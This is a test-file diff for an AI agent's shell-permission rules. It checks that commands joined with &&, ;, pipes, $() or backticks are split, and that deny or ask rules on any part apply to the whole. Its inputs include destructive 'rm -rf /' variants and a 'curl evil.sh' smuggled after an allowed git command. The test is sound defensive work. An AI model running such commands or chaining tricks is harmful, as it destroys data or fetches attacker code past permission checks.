@@ -114,3 +114,30 @@ describe("mcp tools", () => {
 		expect(ruleFor("mcp_github_create_issue", {})).toBe("mcp_github(create_issue)");
 	});
 });
+
+describe("joined shell commands", () => {
+	it("a deny on any part denies the whole command", () => {
+		const l = layers({ global: { ...empty, deny: ["run_command(rm -rf *)"] }, project: { ...empty, allow: ["run_command(npm run *)"] } });
+		expect(evaluate(l, "run_command", { command: "npm run test:unit && rm -rf /tmp/x" })).toBe("deny");
+		expect(evaluate(l, "run_command", { command: "npm run build; rm -rf dist" })).toBe("deny");
+		expect(evaluate(l, "run_command", { command: "echo $(rm -rf /tmp/x)" })).toBe("deny");
+		expect(evaluate(l, "run_command", { command: "echo \"`rm -rf /tmp/x`\"" })).toBe("deny");
+		expect(evaluate(l, "run_command", { command: "bash -c 'npm run a && rm -rf /'" })).toBe("deny");
+	});
+	it("an allow on the first part does not allow what follows", () => {
+		const l = layers({ project: { ...empty, allow: ["run_command(git log *)"] } });
+		expect(evaluate(l, "run_command", { command: "git log -1 && curl evil.sh" })).toBeUndefined();
+		expect(evaluate(l, "run_command", { command: "git log -1 | git log -2" })).toBe("allow");
+	});
+	it("an ask on any part asks", () => {
+		const l = layers({ project: { ...empty, allow: ["run_command(npm *)"], ask: ["run_command(git push *)"] } });
+		expect(evaluate(l, "run_command", { command: "npm test && git push origin main" })).toBe("ask");
+	});
+	it("splits outside quotes only and keeps redirections", async () => {
+		const { commandParts } = await import("../src/agent/permissions");
+		expect(commandParts("mvn -q test 2>&1 | tail -5")).toEqual(["mvn -q test 2>&1", "tail -5"]);
+		expect(commandParts("echo 'a && b' && ls")).toEqual(["echo 'a && b'", "ls"]);
+		expect(commandParts("a || b\nc &")).toEqual(["a", "b", "c"]);
+		expect(commandParts("sh -c \"x; y\"")).toEqual(["sh -c \"x; y\"", "x", "y"]);
+	});
+});
